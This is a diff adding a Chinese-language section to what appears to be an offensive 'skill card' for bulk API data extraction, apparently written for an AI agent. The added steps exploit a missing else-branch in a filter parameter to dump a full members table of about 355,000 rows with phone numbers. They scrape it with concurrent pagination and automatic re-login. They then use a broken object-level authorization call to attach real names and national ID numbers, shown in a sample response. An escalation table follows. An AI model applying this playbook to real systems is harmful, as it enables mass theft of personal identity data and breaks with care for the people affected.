@@ -135,6 +135,38 @@ for i in $(seq 1 60); do curl -s -X POST 'https://<TARGET>/api/index/newaddlist'
   -d '{"page":1}' | jq -r '.data[]?.id'; done | sort -u | wc -l
 ```
 
+### 补充：api-bulk-table-dump 的可执行细节
+
+> 源卡 `hermes-skills/security/api-bulk-table-dump/SKILL.md`（36672 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**2. 核心杠杆：枚举型过滤参数失效（一跳到底）**
+
+```bash
+典型实现：
+  if ($level == 1)      $q->where('parent_id', $me);
+  elseif ($level == 2)  $q->where('parent_two_id', $me);
+  // 没有 else，默认 $q 只是 Model::query()
+正常：level=1..3 → 只返回自己下级
+test：level=0    → 整张 members 表（本案 355,349 行，每行带完整手机号）
+```
+
+**3. 分页拖全量（并发 + 断点续跑）**
+
+```python
+# 关键点：
+# 1) limit 先试到服务端上限（本案封顶 50，传 100 也只回 50）
+# 2) ThreadPoolExecutor(8~40) 按页并发；每页 append 到 JSONL，state 文件记最后成功页
+# 3) 403 自动重登换 token（Laravel 加密 token 约 10–20 分钟过期）
+# 4) 结束时按主键 dedupe —— 并发+重试必然产生重复页（本案 355,650 行去重后 355,350）
+```
+
+**4. BOLA 回填敏感列（把脱敏表变实名库）**
+
+```bash
+GET/POST /Member/getMemberInfo?phone=139xxxxxxxx
+→ {"realname":"王朝阳","id_number":"140825200703129512"}   # 完整姓名 + 身份证
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
